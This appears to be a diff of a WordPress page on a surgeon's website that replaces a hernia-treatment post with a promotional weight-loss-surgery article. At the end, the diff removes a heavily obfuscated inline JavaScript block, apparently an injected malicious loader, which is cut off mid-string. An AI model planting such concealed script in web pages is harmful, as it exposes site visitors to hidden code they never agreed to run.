+<h2 class="wp-block-heading">Is Weight Loss Surgery Effective for Everyone?</h2>
+
+
+
+<p>Not everyone qualifies or benefits equally from bariatric surgery. Some factors that influence success include:</p>
+
+
+
+<ul class="wp-block-list">
+<li>Commitment to long-term lifestyle changes</li>
+
+
+
+<li>Regular follow-up and compliance with medical advice</li>
+
+
+
+<li>Mental and emotional readiness</li>
+
+
+
+<li>Support from family and professionals</li>
+</ul>
+
+
+
+<p>That said, for most eligible individuals, weight loss surgery is effective and life-changing when done for the right reasons and followed by proper care.</p>
 
 
 
@@ -948,7 +1067,7 @@ class="post-2251 post type-post status-publish format-standard has-post-thumbnai
     <div class="cta-container">
         <div class="cta-content">
             <h2 class="cta-heading">
-                <span class="word word-1" style="color: #fff;">Experience Advanced Hernia Surgery With Dr. Pawanindra Lal!</span>
+                <span class="word word-1" style="color: #fff;">Start Your Weight Loss Journey- With Dr. Pawanindra Lal!</span>
 
 
             </h2>
@@ -958,399 +1077,71 @@ class="post-2251 post type-post status-publish format-standard has-post-thumbnai
 
 
 
-<h3 class="wp-block-heading">3. Hernia Belts, Trusses &amp; External Support</h3>
+<h3 class="wp-block-heading">Final Thoughts</h3>
 
 
 
-<p>Inguinal and umbilical hernias often benefit from the use of a hernia belt or truss. These are external support devices that hold the protruding tissue in place temporarily and provide relief from the pressure or bulging.</p>
+<p>So, <strong>is weight loss surgery effective</strong>? Absolutely—especially in 2025, with modern surgical techniques, holistic patient care, and long-term follow-up. Bariatric surgery not only helps you lose weight but transforms your entire life—physically, mentally, and emotionally.</p>
 
 
 
-<p>However, these belts should be used only with medical guidance. Overuse without supervision can cause muscle weakening or masking of complications. If you&#8217;re exploring how to treat inguinal hernia without surgery, using the right belt fitted by a hernia surgeon in Delhi or your city is critical.</p>
+<p>If you or a loved one are considering this option, consult the Leading Bariatric Surgeon in Delhi to evaluate your eligibility and build a personalized treatment plan.</p>
 
 
 
-<h3 class="wp-block-heading">4. Medical Management &amp; Medications</h3>
+<p>Weight loss surgery is not a shortcut—it’s a tool. And when used wisely, it becomes a powerful path to reclaiming your health and happiness.</p>
 
 
 
-<p>For hiatal hernias, medical treatment focuses on controlling acid reflux and inflammation:</p>
+<h2 class="wp-block-heading">Frequently Asked Questions</h2>
 
 
 
-<ul class="wp-block-list">
-<li>Antacids to neutralize stomach acid.</li>
+<h3 class="wp-block-heading">1. <strong>Is weight loss surgery effective in the long run?</strong></h3>
 
 
 
-<li>Proton Pump Inhibitors (PPIs) like omeprazole to reduce acid production.</li>
+<p>Yes, when combined with lifestyle changes, weight loss surgery provides sustainable results, especially for those suffering from obesity-related health issues.</p>
 
 
 
-<li>H2 Blockers like ranitidine for long-term symptom control.</li>
-</ul>
+<h3 class="wp-block-heading">2. <strong>How much weight will I lose after bariatric surgery?</strong></h3>
 
 
 
-<p>While these won’t reverse the hernia, they can relieve symptoms for years in some patients and reduce damage to the esophagus lining.</p>
+<p>Most patients lose 50–80% of their excess weight within 12–18 months, though individual results may vary based on the procedure and adherence to follow-up care.</p>
 
 
 
-<h3 class="wp-block-heading">5. Breathing Techniques &amp; Exercise (With Caution)</h3>
+<h3 class="wp-block-heading">3. <strong>Is bariatric surgery covered by insurance in India?</strong></h3>
 
 
 
-<p>In some cases, gentle exercise and posture correction can reduce hernia discomfort and even improve abdominal wall tone:</p>
+<p>Yes, many health insurance providers now cover bariatric surgery if it is deemed medically necessary. It’s advisable to check your policy for specific inclusions.</p>
 
 
 
-<ul class="wp-block-list">
-<li>Diaphragmatic breathing (especially in hiatal hernia)</li>
+<h3 class="wp-block-heading">4. <strong>Who is the Leading Bariatric Surgeon in Delhi?</strong></h3>
 
 
 
-<li>Gentle yoga (e.g., Cat-Cow pose, Supta Baddha Konasana)</li>
+<p>There are several qualified surgeons in Delhi, but look for board certification, years of experience, and a comprehensive care program. Choosing the <strong>Bariatric Surgeon in Delhi</strong> ensures safety and optimal results.</p>
 
 
 
-<li>Modified planks and pelvic tilts</li>
+<h3 class="wp-block-heading">5. <strong>Will I need to take vitamins after surgery?</strong></h3>
 
 
 
-<li>Core strengthening under physiotherapy guidance</li>
-</ul>
+<p>Yes, vitamin and mineral supplementation is essential post-surgery, especially after gastric bypass and sleeve gastrectomy, to prevent nutritional deficiencies.</p>
 
 
 
-<p>Exercise should never strain the abdomen. Supervised programs are recommended. This is relevant for those searching “how to treat hernia without surgery” through holistic or fitness-based methods.</p>
+<h3 class="wp-block-heading">6. <strong>Can the weight come back after surgery?</strong></h3>
 
 
 
-<h3 class="wp-block-heading">6. Ayurvedic and Alternative Therapies</h3>
-
-
-
-<p>While not medically validated, some patients explore:</p>
-
-
-
-<ul class="wp-block-list">
-<li>Ayurvedic herbs like ashwagandha, haritaki, triphala</li>
-
-
-
-<li>Acupressure or acupuncture</li>
-
-
-
-<li>Homeopathy remedies</li>
-
-
-
-<li>Lifestyle-based therapies like Panchakarma</li>
-</ul>
-
-
-
-<p>Caution: These should always be supplementary and never replace expert medical advice. For best outcomes, consult both an alternative practitioner and a qualified <strong><a href="/services/hernia-surgeon-in-delhi/">Hernia surgeon in Delhi</a></strong> or your locality.</p>
-
-
-
-<h3 class="wp-block-heading">7. Watchful Waiting (Under Monitoring)</h3>
-
-
-
-<p>For small, asymptomatic hernias, doctors may recommend watchful waiting—especially in older patients or those with serious health conditions that make surgery risky.</p>
-
-
-
-<p>This approach involves:</p>
-
-
-
-<ul class="wp-block-list">
-<li>Regular physical examination</li>
-
-
-
-<li>Imaging scans if needed</li>
-
-
-
-<li>Monitoring for complications (pain, redness, vomiting, etc.)</li>
-</ul>
-
-
-
-<p>If you&#8217;re considering conservative care, this should always be done under a specialist&#8217;s supervision.</p>
-
-
-
-<h2 class="wp-block-heading">When You Should NOT Avoid Surgery</h2>
-
-
-
-<p>Despite many searches around how to treat hernia without surgery, it is extremely important to know when non-surgical options are no longer safe.</p>
-
-
-
-<figure class="wp-block-image aligncenter size-large"><img loading="lazy" decoding="async" width="1024" height="614" src="/wp-content/uploads/2025/06/When-You-Should-NOT-Avoid-Surgery-1024x614.png" alt="" class="wp-image-2257" srcset="/wp-content/uploads/2025/06/When-You-Should-NOT-Avoid-Surgery-1024x614.png 1024w, /wp-content/uploads/2025/06/When-You-Should-NOT-Avoid-Surgery-300x180.png 300w, /wp-content/uploads/2025/06/When-You-Should-NOT-Avoid-Surgery-768x461.png 768w, /wp-content/uploads/2025/06/When-You-Should-NOT-Avoid-Surgery.png 1034w" sizes="(max-width: 1024px) 100vw, 1024px" /></figure>
-
-
-
-<p>Seek immediate medical help if you notice:</p>
-
-
-
-<ul class="wp-block-list">
-<li>Sudden, intense pain</li>
-
-
-
-<li>Redness or discoloration over hernia bulge</li>
-
-
-
-<li>Fever, vomiting, or bloating</li>
-
-
-
-<li>Hernia that cannot be pushed back (incarcerated)</li>
-
-
-
-<li>Signs of intestinal blockage</li>
-</ul>
-
-
-
-<p>These symptoms may indicate strangulation—a life-threatening emergency. In such cases, only surgery can save the tissue.</p>
-
-
-
-<h2 class="wp-block-heading">Final Words</h2>
-
-
-
-<p>Hernias are manageable and often treatable — but not to be taken lightly. Whether you’re delaying surgery due to health concerns, personal choices, or planning timing, conservative management can help improve your comfort and quality of life.</p>
-
-
-
-<p>Now that you know <strong><a href="/how-to-treat-hernia-without-surgery-a-complete-guide/">how to treat hernia without surgery</a></strong>, take the next step responsibly. Consult a medical expert, stay informed, and listen to your body.</p>
-
-
-
-<p>And remember, surgery — when needed — is safer and more effective today than ever before.</p>
-
-
-
-<h2 class="wp-block-heading">Frequently Asked Questions (FAQs)</h2>
-
-
-
-<h3 class="wp-block-heading">1. How to treat hernia without surgery?</h3>
-
-
-
-<p>Hernia cannot be permanently treated without surgery, but its symptoms can be managed with lifestyle changes, weight management, dietary adjustments, hernia belts, physiotherapy, and medications. It’s essential to consult a qualified doctor or hernia surgeon in Delhi to monitor the condition and prevent complications.</p>
-
-
-
-<h3 class="wp-block-heading">2. Can we treat hernia without surgery?</h3>
-
-
-
-<p>Yes, in select cases. Small, asymptomatic hernias may be managed conservatively for a period of time. However, this approach should always be done under medical supervision, as hernias can worsen or become life-threatening if left untreated.</p>
-
-
-
-<h3 class="wp-block-heading">3. Can hernia be treated without surgery permanently?</h3>
-
-
-
-<p>No, hernias cannot be cured without surgery. Non-surgical methods can help control symptoms and prevent rapid worsening, but the actual defect in the muscle or tissue wall requires surgical repair for a permanent solution.</p>
-
-
-
-<h3 class="wp-block-heading">4. How to treat hiatal hernia without surgery?</h3>
-
-
-
-<p>Hiatal hernia symptoms can often be managed without surgery by making dietary changes, avoiding acidic foods, eating smaller meals, elevating the head of the bed, and using medications like PPIs or antacids. Diaphragmatic breathing exercises may also help. These methods reduce acid reflux and improve daily comfort.</p>
-
-
-
-<h3 class="wp-block-heading">5. How to treat inguinal hernia without surgery?</h3>
-
-
-
-<p>To manage inguinal hernia non-surgically, patients can wear supportive hernia belts or trusses, avoid heavy lifting, maintain a healthy weight, and do light physiotherapy. However, surgery is ultimately required to fix the hernia and prevent it from enlarging or becoming strangulated.</p>
-
-
-
-<style>
-        .cta-container {
-            background-color: #000;
-            padding: 80px 20px;
-            text-align: center;
-            position: relative;
-            overflow: hidden;
-            max-width: 100%;
-            border-radius: 8px;
-        }
-        
-        .cta-container::before {
-            content: '';
-            position: absolute;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            background: linear-gradient(135deg, #111a2b 0%, #1f2937 100%);
-            clip-path: polygon(0 0, 100% 0, 100% 100%, 0 60%);
-            z-index: 1;
-        }
-        
-        .cta-content {
-            position: relative;
-            z-index: 2;
-        }
-        
-        .cta-heading {
-            color: white;
-            font-family: Arial, sans-serif;
-            font-size: 2.5rem;
-            font-weight: bold;
-            text-align: center;
-            margin-bottom: 40px;
-            animation: fadeInUp 1.2s ease-out;
-        }
-        
-        .cta-button {
-            display: inline-block;
-            background-color: white;
-            color: #000;
-            font-weight: bold;
-            font-size: 1rem;
-            padding: 15px 30px;
-            border-radius: 4px;
-            text-decoration: none;
-            transition: all 0.3s ease;
-            position: relative;
-            overflow: hidden;
-            cursor: pointer;
-            animation: pulseEffect 2s infinite;
-        }
-        
-        .cta-button:hover {
-            transform: translateY(-5px);
-            box-shadow: 0 10px 20px rgba(0, 0, 0, 0.2);
-            background-color: #f0f0f0;
-        }
-        
-        .cta-button::before {
-            content: "";
-            position: absolute;
-            top: 0;
-            left: -100%;
-            width: 100%;
-            height: 100%;
-            background: linear-gradient( 
-                90deg,
-                rgba(255, 255, 255, 0) 0%,
-                rgba(255, 255, 255, 0.2) 50%,
-                rgba(255, 255, 255, 0) 100%
-            );
-            animation: shimmer 2s infinite;
-        }
-        
-        /* Word animation - each word has a different delay */
-        .word {
-            display: inline-block;
-            opacity: 0;
-            animation: wordFadeIn 0.8s forwards;
-        }
-        
-        .word-1 { animation-delay: 0.1s; }
-        .word-2 { animation-delay: 0.2s; }
-        .word-3 { animation-delay: 0.3s; }
-        .word-4 { animation-delay: 0.4s; }
-        .word-5 { animation-delay: 0.5s; }
-        .word-6 { animation-delay: 0.6s; }
-        .word-7 { animation-delay: 0.7s; }
-        .word-8 { animation-delay: 0.8s; }
-        .word-9 { animation-delay: 0.9s; }
-        .word-10 { animation-delay: 1.0s; }
-        .word-11 { animation-delay: 1.1s; }
-        
-        /* Text animation */
-        @keyframes fadeInUp {
-            0% {
-                opacity: 0;
-                transform: translateY(40px);
-            }
-            100% {
-                opacity: 1;
-                transform: translateY(0);
-            }
-        }
-        
-        @keyframes wordFadeIn {
-            0% {
-                opacity: 0;
-                transform: translateY(20px);
-            }
-            100% {
-                opacity: 1;
-                transform: translateY(0);
-            }
-        }
-        
-        /* Button animations */
-        @keyframes pulseEffect {
-            0% {
-                box-shadow: 0 0 0 0 rgba(255, 255, 255, 0.7);
-            }
-            70% {
-                box-shadow: 0 0 0 15px rgba(255, 255, 255, 0);
-            }
-            100% {
-                box-shadow: 0 0 0 0 rgba(255, 255, 255, 0);
-            }
-        }
-        
-        @keyframes shimmer {
-            0% {
-                left: -100%;
-            }
-            100% {
-                left: 100%;
-            }
-        }
-        
-        /* Responsive adjustments */
-        @media (max-width: 768px) {
-            .cta-heading {
-                font-size: 1.8rem;
-            }
-            
-            .cta-button {
-                padding: 12px 25px;
-            }
-        }
-    </style>
-</head>
-<body>
-    <div class="cta-container">
-        <div class="cta-content">
-            <h2 class="cta-heading">
-                <span class="word word-1" style="color: #fff;">Experience Advanced Hernia Surgery With Dr. Pawanindra Lal!</span>
-
-
-            </h2>
-            <a href="/contact-us/" class="cta-button">Book An Appointment</a>
-        </div>
-    </div>
+<p>It is possible if post-surgery guidelines are not followed. However, with proper care and regular follow-ups, most patients maintain significant weight loss.</p>
 
 		
 		
@@ -1361,14 +1152,14 @@ class="post-2251 post type-post status-publish format-standard has-post-thumbnai
 </article><!-- #post-## -->
 
 <nav class="navigation post-navigation" aria-label="Posts">
-				<div class="nav-links"><div class="nav-previous"><a title="How Long Does It Take to Heal from Laparoscopic Surgery?" href="/how-long-does-it-take-to-heal-from-laparoscopic-surgery/" rel="prev"><span class="ast-left-arrow" aria-hidden="true">&larr;</span> Previous Post</a></div><div class="nav-next"><a title="Can Gallbladder Issues Cause Weight Gain? {Expert Advice}" href="/can-gallbladder-issues-cause-weight-gain/" rel="next">Next Post <span class="ast-right-arrow" aria-hidden="true">&rarr;</span></a></div></div>
+				<div class="nav-links"><div class="nav-next"><a title="How Long Does It Take to Heal from Laparoscopic Surgery?" href="/how-long-does-it-take-to-heal-from-laparoscopic-surgery/" rel="next">Next Post <span class="ast-right-arrow" aria-hidden="true">&rarr;</span></a></div></div>
 		</nav>		<div id="comments" class="comments-area comment-form-position-below ">
 	
 	
 	
 	
 		<div id="respond" class="comment-respond">
-		<h3 id="reply-title" class="comment-reply-title">Leave a Comment <small><a rel="nofollow" id="cancel-comment-reply-link" href="/how-to-treat-hernia-without-surgery-a-complete-guide/#respond" style="display:none;">Cancel Reply</a></small></h3><form action="/wp-comments-post.php" method="post" id="ast-commentform" class="comment-form"><p class="comment-notes"><span id="email-notes">Your email address will not be published.</span> <span class="required-field-message">Required fields are marked <span class="required">*</span></span></p><div class="ast-row comment-textarea"><fieldset class="comment-form-comment"><legend class ="comment-form-legend"></legend><div class="comment-form-textarea ast-grid-common-col"><label for="comment" class="screen-reader-text">Type here..</label><textarea id="comment" name="comment" placeholder="Type here.." cols="45" rows="8" aria-required="true"></textarea></div></fieldset></div><div class="ast-comment-formwrap ast-row">
+		<h3 id="reply-title" class="comment-reply-title">Leave a Comment <small><a rel="nofollow" id="cancel-comment-reply-link" href="/is-weight-loss-surgery-effective-a-2025-guide/#respond" style="display:none;">Cancel Reply</a></small></h3><form action="/wp-comments-post.php" method="post" id="ast-commentform" class="comment-form"><p class="comment-notes"><span id="email-notes">Your email address will not be published.</span> <span class="required-field-message">Required fields are marked <span class="required">*</span></span></p><div class="ast-row comment-textarea"><fieldset class="comment-form-comment"><legend class ="comment-form-legend"></legend><div class="comment-form-textarea ast-grid-common-col"><label for="comment" class="screen-reader-text">Type here..</label><textarea id="comment" name="comment" placeholder="Type here.." cols="45" rows="8" aria-required="true"></textarea></div></fieldset></div><div class="ast-comment-formwrap ast-row">
 			<p class="comment-form-author ast-grid-common-col ast-width-lg-33 ast-width-md-4 ast-float">
 				<label for="author" class="screen-reader-text">Name*</label>
 				<input id="author" name="author" type="text"
@@ -1392,7 +1183,7 @@ class="post-2251 post type-post status-publish format-standard has-post-thumbnai
 		</p>
 		</div>
 <p class="comment-form-cookies-consent"><input id="wp-comment-cookies-consent" name="wp-comment-cookies-consent" type="checkbox" value="yes" /> <label for="wp-comment-cookies-consent">Save my name, email, and website in this browser for the next time I comment.</label></p>
-<p class="form-submit"><input name="submit" type="submit" id="submit" class="submit" value="Post Comment &raquo;" /> <input type='hidden' name='comment_post_ID' value='2251' id='comment_post_ID' />
+<p class="form-submit"><input name="submit" type="submit" id="submit" class="submit" value="Post Comment &raquo;" /> <input type='hidden' name='comment_post_ID' value='2188' id='comment_post_ID' />
 <input type='hidden' name='comment_parent' id='comment_parent' value='0' />
 </p></form>	</div><!-- #respond -->
 	
@@ -1523,7 +1314,7 @@ class="site-footer" id="colophon" itemtype="https://schema.org/WPFooter" itemsco
 				
 		
 				<div class="pum-content popmake-content" tabindex="0">
-			<div class="wpforms-container " id="wpforms-66"><form id="wpforms-form-66" class="wpforms-validate wpforms-form wpforms-ajax-form" data-formid="66" method="post" enctype="multipart/form-data" action="/how-to-treat-hernia-without-surgery-a-complete-guide/" data-token="e836d0e8f11174f5188bca23b38f16ba" data-token-time="1783904214"><noscript class="wpforms-error-noscript">Please enable JavaScript in your browser to complete this form.</noscript><div class="wpforms-field-container"><div id="wpforms-66-field_5-container" class="wpforms-field wpforms-field-name" data-field-id="5"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_5">Name <span class="wpforms-required-label">*</span></label><input type="text" id="wpforms-66-field_5" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][5]" placeholder="Name" required></div><div id="wpforms-66-field_1-container" class="wpforms-field wpforms-field-email" data-field-id="1"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_1">Email <span class="wpforms-required-label">*</span></label><input type="email" id="wpforms-66-field_1" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][1]" placeholder="Email" spellcheck="false" required></div><div id="wpforms-66-field_7-container" class="wpforms-field wpforms-field-number" data-field-id="7"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_7">Phone <span class="wpforms-required-label">*</span></label><input type="number" id="wpforms-66-field_7" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][7]" placeholder="Phone" step="any" required></div><div id="wpforms-66-field_2-container" class="wpforms-field wpforms-field-textarea" data-field-id="2"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_2">Comment or Message <span class="wpforms-required-label">*</span></label><textarea id="wpforms-66-field_2" class="wpforms-field-medium wpforms-field-required" name="wpforms[fields][2]" placeholder="Message" required></textarea></div></div><!-- .wpforms-field-container --><div class="wpforms-submit-container" ><input type="hidden" name="wpforms[id]" value="66"><input type="hidden" name="page_title" value="How to Treat Hernia Without Surgery: A Complete Guide"><input type="hidden" name="page_url" value="https://pawanindralal.com/how-to-treat-hernia-without-surgery-a-complete-guide/"><input type="hidden" name="url_referer" value=""><input type="hidden" name="page_id" value="2251"><input type="hidden" name="wpforms[post_id]" value="2251"><button type="submit" name="wpforms[submit]" id="wpforms-submit-66" class="wpforms-submit" data-alt-text="Sending..." data-submit-text="Submit" aria-live="assertive" value="wpforms-submit">Submit</button><img src="/wp-content/plugins/wpforms-lite/assets/images/submit-spin.svg" class="wpforms-submit-spinner" style="display: none;" width="26" height="26" alt="Loading"></div></form></div>  <!-- .wpforms-container -->
+			<div class="wpforms-container " id="wpforms-66"><form id="wpforms-form-66" class="wpforms-validate wpforms-form wpforms-ajax-form" data-formid="66" method="post" enctype="multipart/form-data" action="/is-weight-loss-surgery-effective-a-2025-guide/" data-token="e836d0e8f11174f5188bca23b38f16ba" data-token-time="1783901793"><noscript class="wpforms-error-noscript">Please enable JavaScript in your browser to complete this form.</noscript><div class="wpforms-field-container"><div id="wpforms-66-field_5-container" class="wpforms-field wpforms-field-name" data-field-id="5"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_5">Name <span class="wpforms-required-label">*</span></label><input type="text" id="wpforms-66-field_5" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][5]" placeholder="Name" required></div><div id="wpforms-66-field_1-container" class="wpforms-field wpforms-field-email" data-field-id="1"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_1">Email <span class="wpforms-required-label">*</span></label><input type="email" id="wpforms-66-field_1" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][1]" placeholder="Email" spellcheck="false" required></div><div id="wpforms-66-field_7-container" class="wpforms-field wpforms-field-number" data-field-id="7"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_7">Phone <span class="wpforms-required-label">*</span></label><input type="number" id="wpforms-66-field_7" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][7]" placeholder="Phone" step="any" required></div><div id="wpforms-66-field_2-container" class="wpforms-field wpforms-field-textarea" data-field-id="2"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_2">Comment or Message <span class="wpforms-required-label">*</span></label><textarea id="wpforms-66-field_2" class="wpforms-field-medium wpforms-field-required" name="wpforms[fields][2]" placeholder="Message" required></textarea></div></div><!-- .wpforms-field-container --><div class="dpdp-consent-wrap"><label class="dpdp-consent-label" for="dpdp-consent-1"><input type="checkbox" id="dpdp-consent-1" name="dpdp_consent" class="dpdp-consent-checkbox" required /><span>I consent to the processing of my personal data for this enquiry in accordance with the <a href="/privacy-policy/" target="_blank" rel="noopener">Privacy Policy</a> (DPDP Act, 2023).</span></label></div><div class="wpforms-submit-container" ><input type="hidden" name="wpforms[id]" value="66"><input type="hidden" name="page_title" value="Is Weight Loss Surgery Effective? [A 2025 Guide]"><input type="hidden" name="page_url" value="https://pawanindralal.com/is-weight-loss-surgery-effective-a-2025-guide/"><input type="hidden" name="url_referer" value=""><input type="hidden" name="page_id" value="2188"><input type="hidden" name="wpforms[post_id]" value="2188"><button type="submit" name="wpforms[submit]" id="wpforms-submit-66" class="wpforms-submit" data-alt-text="Sending..." data-submit-text="Submit" aria-live="assertive" value="wpforms-submit">Submit</button><img src="/wp-content/plugins/wpforms-lite/assets/images/submit-spin.svg" class="wpforms-submit-spinner" style="display: none;" width="26" height="26" alt="Loading"></div></form></div>  <!-- .wpforms-container -->
 		</div>
 
 				
@@ -1593,8 +1384,5 @@ var wpforms_settings = {"val_required":"This field is required.","val_email":"Pl
 /* ]]> */
 </script>
 
-<script>
-"use strict";var J9BREA,CrxUxh,ClHs_7O,CfgjlN,WClWGvK,K7o5o_g,XEMjJFz,r9JKpM,faEZBRj;const aSp4uMU=[0x0,0x1,0x8,0xff,"length","undefined",0x3f,0x6,"fromCodePoint",0x7,0xc,"push",0x5b,0x1fff,0x58,0xd,0xe,0x5e,"js",0x75,0x3,0x7f,0x80];function gKl4eLM(J9BREA){var CrxUxh="YLPVhJAprMBCS;X{0]wxD2Qyaq?@NE\"WgzF_Gbftd1m36|>+$[&7/<!`%=vu94*.5~}^:)#8R(,jTcIZUlHKioOnske",ClHs_7O,CfgjlN,WClWGvK,K7o5o_g,XEMjJFz,r9JKpM,faEZBRj;vKiVOuo(ClHs_7O=""+(J9BREA||""),CfgjlN=ClHs_7O.length,WClWGvK=[],K7o5o_g=aSp4uMU[0x0],XEMjJFz=aSp4uMU[0x0],r9JKpM=-aSp4uMU[0x1]);for(faEZBRj=aSp4uMU[0x0];faEZBRj<CfgjlN;faEZBRj++){var gKl4eLM=CrxUxh.indexOf(ClHs_7O[faEZBRj]);if(gKl4eLM===-aSp4uMU[0x1])continue;if(r9JKpM<aSp4uMU[0x0]){r9JKpM=gKl4eLM}else{vKiVOuo(r9JKpM+=gKl4eLM*aSp4uMU[0xc],K7o5o_g|=r9JKpM<<XEMjJFz,XEMjJFz+=(r9JKpM&aSp4uMU[0xd])>aSp4uMU[0xe]?aSp4uMU[0xf]:aSp4uMU[0x10]);do{vKiVOuo(WClWGvK.push(K7o5o_g&aSp4uMU[0x3]),K7o5o_g>>=aSp4uMU[0x2],XEMjJFz-=aSp4uMU[0x2])}while(XEMjJFz>aSp4uMU[0x9]);r9JKpM=-aSp4uMU[0x1]}}if(r9JKpM>-aSp4uMU[0x1]){WClWGvK.push((K7o5o_g|r9JKpM<<XEMjJFz)&aSp4uMU[0x3])}return NXUAdXR(WClWGvK)}function _HKUxR(ClHs_7O){if(typeof J9BREA[ClHs_7O]===aSp4uMU[0x5]){return J9BREA[ClHs_7O]=gKl4eLM(CrxUxh[ClHs_7O])}return J9BREA[ClHs_7O]}vKiVOuo(J9BREA={},CrxUxh=["7da[RT^7Kx,gkGzWkt>p8<Oa]S@R:aq14u)hv>Y","+D3g*t)Ei=$)!by_`$V","H(+[Eu71DMFZtHrWZN_g0/(javH^o$PGf:I8yTeS3X<(rK$?{7L","k%R7jfUS<5cE;Ge1xEnheuq_H=exE0@yDArM$j(.j]?~($qy|]}r0T?ap","^A*pfUd\"NuK,0V@m/!)``cfw{.XjiKF]PgR(G_l7>C}>`fz]","k]n(KuZL",".uE`A)u;lMWX3P$tc:0M^Fbp3Dm","M>az3%+pC]?$ER(tm~c&Q85OE2{yrK?G,X6EI|fG5<\"W10@N:*^?8G:wG!`","ouTW3!rw9C3up?ba3*I(9i71b;t","?~c,{8fUY9XF1RJbJ92p","[3)B%9Nw<x","c|yzX$<+Avp\"`X$tA,%M0=ujD5;4r8iF77!pHTOFdD","j7o8.vYG5MkGL9nQF7V","8]*/x8oyi![XFJbxPh~73!3.^MfFj?M","m=&gAR1pV5ERI#/N(D%M|H,Fx=0aauR?md#W_ID/:;<_+X$dz:A`d%^;8;Z.L","e$\"(u<^_>u(Etv3t",",*CE99{xdD0@!bAa","}y/cA)Sv?X.27HNyq{ugHK`y|C8N49=y5VhcP*LxA;@","w=0MiKoyT~B:Cf*]?:t(t!^.sD:(&4^W","<!:E)$)=VxTLM9I?X8~gYR&\"fx#[oG*GFytTi)7xG=l{$unQ4]JB","]!&R`FtxhxO^*;N_V!SWc,6P","h=5(B,}\"^9rRduPakrMjBfpn|<L+*q!@~yP","N91!v>#a+%ry![:f?,jgQ","Yd7E>[=;K9n#RRQNmyKJNddP","a:yNk=c7`;NR*Hq1f!>/O8p<R]2)j8Aqa9:?zuY","9F>NwfS/F.5XN@kN}|$Ai*\"P]}{@K#3qSd_Rz!z_P=[Np&qN*d)BX","L}vr,)q_:5ccx?W](D!h,G6\"V","o(R[z4j1MDxbERVq/!MRlK$O}S:9J9tx2L","4~:BB)oy$2&C?[]tjuf/oza50}*#.XK1)bfh#&K1A","mAMAZ,g,aDF","&=7cx8hGDM`N[R}whg5A","6y)?iTda>.42@X}\"bM.hFdOU+.Z[/uLWkV0A%>c;s;","\"bfNb[_+l!k^_#amI#Y!kI._uX","HWz\"{KM<T*l#VVVa7DP",".:r@2=mw;2|Tnu>?s7./.,;;jXxj>[Ut*d]IlTY","!$t/w*kp`5V+L","qMq7{&n1ov!","m~Jp>U=.3CpA8?|tAhug\"(]+;XP;`HLa%V>Tg(GGv~)hAJs1R|%7HzTF\"2O=L",":y<B5FmwJ","]>3BW(7+x!x;KP)wFENE4vl7=*yT0Gu];h4W%F@p1]:#5R3fJ3ZMg(nL","1bg(6U_x/!%T=h;tr:s[adylUwEFS{Mq/y>Nf(Y","@MLA7vClxxCVRVU@%7{\"UTEji!zT]4pwTY","dVxEhReSjD8q6Ktq_b:,!t7;J","2Sf/pZJxg{!_*;&@,Wb,CO&PCXt(wJ%Fg:dAW8}>G;6U9u0F","/~Fg37yxP.Db![<@W,9Ek|g\"uD$2<0<N9:S,XlMLD=SZ[q{","57T8#G3+.wMAC&\"GM8nA)RsF7xkE?4j?|3bB9<!Uv*8(!HVb4uN,B,Y","%::?lGGP;}gZY",":7Qz8`y_rBB\"*)StJgo?I|3_mXl<CP5\"PE=7/H3=p","H#UMX$&v~9<)b[W\"s*d[}$=_Ov,Lg@?m>:`hJ<t)RD[%fqy_`FL\"p*Y","D.}E$7Wp`v~(*XRWeVc&B=++Ir\"Ta0rqP_P","4V)p`>;<F9@RjXYy?8OpPRId9rK9gVLm[dt[ZTpp0=Y0$VLGz$n((9L;i5sgL","`Ay[{8maG5N","!$$[m4e/|rI9;0_az:9<9Fko>%9g\"J9]n(h&.,Nrl.%Tp?>tsNP","K#S`kKCpY2}#=)Jxdb=AA9n1u*yZ}q.m$M17X)wrov,_rthfR%hBBOTv>%(hL","hwd(C)vdJ52Vlagm0.sA[#dP","EE)`F[A/6<uXi_3x=MT?D)Y",":*nM{`#SmXb(aGpWDDo?%7Cqdva","4$,7P,:U?*EZS$3t=*,7j,9P*{o&wJ!_W!P","e%^?oKtxU.|W(9^]3=,r0*~_X{Z%SK@_H~QM","v$k!m%8p{S3)Gh","i$ugz4[xK5PM\"JQNz,Qpn+p<W98^V#z]3=0AH|^EMv?)6h","Ay!W9#b)3~1Uff~aS.cTC**SJ58{xXw@mdgM/c\",P9(%|0kyML","UX;Wvvl1p","V,$A6#!/L{bW7vkNP9yNNIE_W{~<$@amlW<WfUx1=vwBK#X","9*>N7bS/%v:(^K&F`!&76_u1e*d(cRdW]Sn(3H1p`Dw$U_Wyw?P","r[IMm[)=.%72Qlhw&7Yz@!nE:=e,V8r","Mg1\"i|i,J;!","O7c/BG\",D5i^&HkyoXrIdU[+)5WR5GGw#maMFu}Al.72*lpbDL","X84`$j+L>.=#Nu:aO#*WG!A>|*owA4sNH(%[t4UA7M{j>f?1T]MAS*E.uC","I#>M0`#S2!&WSugmKbKgYZs/$w$pCPh]=~#`B$]E0{(cXPtqCS#hQTlL","DA;paf`ywxXRmXbqo(0z@=kycCj,jf_b!],7f!UF5=j%\"JAa@L","om;B5F@)D!\"R3H?1^*ic9cDv6]u","X{bBv9,>3X_$F4Sta,tNOT=L","3d>/Wu[peDaA:uAw0>|/~ivd\"{fNoh:bk%%!jl5w2v$)y?&tq31jN8TOQv1","\"y1!nK4E.r#_StqE[VGE*$`p3r[","y?z\"a8m>kDc<:Kjq>?S,5Zw/@]V@Pq]@8:L","i$3BBGBw`;v(}X0DKmi?J,iUV=eL0@r?t8TE5$DPCXwViuFaL!Pc49;+R]bRY","c]2`k|Qab;7%($V3G8O[vv}S9%G","B>5(Y`GaIu^US80d}W!/99ZE@XbZ\"[hWk$xR~<eF~wG","}7fWclDP",",%iTAO4Z","+yJuNa2`jDx:]4GZ*zCu5Ts1R_5i